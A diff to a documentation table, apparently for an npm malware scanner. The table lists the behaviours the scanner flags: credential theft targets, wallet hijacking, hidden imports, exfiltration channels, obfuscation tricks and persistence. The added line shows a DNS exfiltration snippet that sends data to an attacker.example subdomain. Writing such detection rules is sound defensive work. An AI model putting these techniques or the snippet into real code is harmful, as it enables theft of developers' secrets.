@@ -99,7 +99,7 @@ Pin actions to a full commit hash as above, not a tag: a tag can be moved to dif
 | **Credential theft** | SSH keys, `.npmrc`, AWS/Docker/Kube configs, shell history, `/etc/passwd`, bulk `process.env` dumps, browser password and cookie stores, Discord tokens, crypto wallets, cloud metadata endpoints |
 | **Browser hijacking** | Overriding `fetch`/`XMLHttpRequest`, hooking `window.ethereum` and other wallets, long lists of wallet addresses (address-swapping malware) |
 | **Hidden imports** | `require()` of a name decoded at runtime (`require(atob(…))`), of a computed name, or through Node's internal loader (`module.constructor._load`) |
-| **Exfiltration** | Discord/Telegram webhooks, OAST and request-bin services, ngrok-style tunnels, hard-coded IP addresses, DNS channels |
+| **Exfiltration** | Discord/Telegram webhooks, OAST and request-bin services, ngrok-style tunnels, hard-coded IP addresses, and data packed into DNS hostnames (`` dns.lookup(`${data}.attacker.example`) ``), the channel dependency-confusion probes use |
 | **Obfuscation** | `javascript-obfuscator` output, long hex/char-code strings, **base64 payloads, which are decoded and scanned as code**, and strings hidden by splitting (`'child_' + 'process'`, `[...].join('')`) or encoding (hex and unicode escapes, `String.fromCharCode`, `Buffer.from(…, 'hex' / 'base64')`, `atob`), which are decoded and joined back **in place** so rules see them in context |
 | **Persistence and spreading** | Shell profile and startup edits, systemd/LaunchAgents, `npm publish` and workflow edits (worm behaviour), cryptominers |
 | **Release diffing** | Risky behaviour that is *new* since the previous release is marked and, in established packages, raised one severity level |
